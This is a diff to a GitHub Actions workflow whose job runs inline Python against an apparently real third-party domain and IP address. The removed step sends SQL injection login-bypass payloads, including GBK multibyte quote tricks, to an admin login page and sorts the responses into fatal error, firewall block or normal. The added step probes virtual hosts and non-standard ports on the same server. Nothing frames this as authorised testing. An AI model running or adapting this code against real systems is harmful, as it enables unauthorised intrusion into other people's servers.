@@ -5,13 +5,18 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: sqli
+      - name: ports
         run: |
           python3 - <<'PY'
-          import requests
-          B='https://mining.aipopo.click/admin/login.php'
-          ps=[b'username=admin%27%7c%7c1%23&password%5B%5D=x', b'username=admin%bf%27%7c%7c1%23&password%5B%5D=x', b'username=admin%bf%27--+-&password%5B%5D=x', b'username=admin%bf%27+OR+1%23&password%5B%5D=x']
-          for p in ps:
-              r=requests.post(B,data=p,headers={'Content-Type':'application/x-www-form-urlencoded'},timeout=15)
-              print('SQLI',p,r.status_code,len(r.content),'FATAL' if 'Fatal error' in r.text else ('WAF' if '网站防火墙' in r.text else 'NORMAL'),flush=True)
+          import http.client,ssl
+          IP='134.122.128.29'
+          hosts=['134.122.128.29','localhost','127.0.0.1','mining.aipopo.click','console-h5.aipopo.click','console.aipopo.click','wss.aipopo.click','aipopo.click','admin.aipopo.click']
+          for h in hosts:
+              try:
+                  c=http.client.HTTPConnection(IP,888,timeout=5); c.request('GET','/',headers={'Host':h}); r=c.getresponse(); d=r.read(500).decode(errors='replace'); print('P888',h,r.status,len(d),r.getheader('location',''),d[:100].replace('\n',' '),flush=True); c.close()
+              except Exception as e: print('P888',h,'ERR',str(e)[:80],flush=True)
+          for p in [8888,8443,7200]:
+              try:
+                  c=http.client.HTTPSConnection(IP,p,context=ssl._create_unverified_context(),timeout=4); c.request('GET','/',headers={'Host':'console-h5.aipopo.click'}); r=c.getresponse(); d=r.read(200).decode(errors='replace'); print('PORT',p,r.status,len(d),d[:80].replace('\n',' '),flush=True); c.close()
+              except Exception as e: print('PORT',p,'ERR',str(e)[:80],flush=True)
           PY
